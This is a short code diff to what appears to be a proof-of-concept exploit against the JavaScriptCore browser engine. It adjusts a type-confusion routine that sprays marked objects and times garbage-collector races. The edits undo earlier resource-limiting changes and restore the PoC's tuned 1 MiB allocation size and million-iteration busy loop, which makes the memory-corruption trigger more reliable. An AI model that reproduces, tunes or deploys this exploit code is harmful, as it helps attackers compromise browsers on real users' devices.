@@ -33,8 +33,11 @@
 
   // ---- FIX 2: bounded allocations.  8 MiB buffers inside a 10k-iteration loop
   // is a Jetsam kill; cap both the per-call count and the buffer size.
+  // 1 MB units are what the PoC tuned: at 8 MB the allocation counter overshoots
+  // JSC's collection threshold in huge steps and pins whatever has not been
+  // reclaimed (the PoC measured 597-776 MB peak and lost 17 of 20 runs).
   var ALLOC_MAX = 2;
-  var ALLOC_SIZE = 0x80000;      // 512 KiB instead of 8 MiB
+  var ALLOC_SIZE = 0x100000;     // 1 MiB, as the PoC tuned it
   function foo(flag, k, allocCount) {
     let A = { p0: 0x41414141, p1: 1.1, p2: 2.2 };
     arr[arr_index] = A;
@@ -46,10 +49,7 @@
     let b = { p0: 0x42424242, p1: 1.1 };
     let f; f = b; if (flag) { f = 1.1; }
     A.p1 = f; let v = 1.1;
-    // ---- FIX 3: the 1e6 busy loop x 1000 calls is a watchdog kill; the loop
-    // only exists to give the concurrent marker something to do.
-    let spins = 20000;
-    for (let i = 0; i < spins; ++i) { for (let j = 0; j < k; ++j) { v = i; v = j; } }
+    for (let i = 0; i < 1e6; ++i) { for (let j = 0; j < k; ++j) { v = i; v = j; } }
     b.p0 = v; b.p1 = a;
   }
 
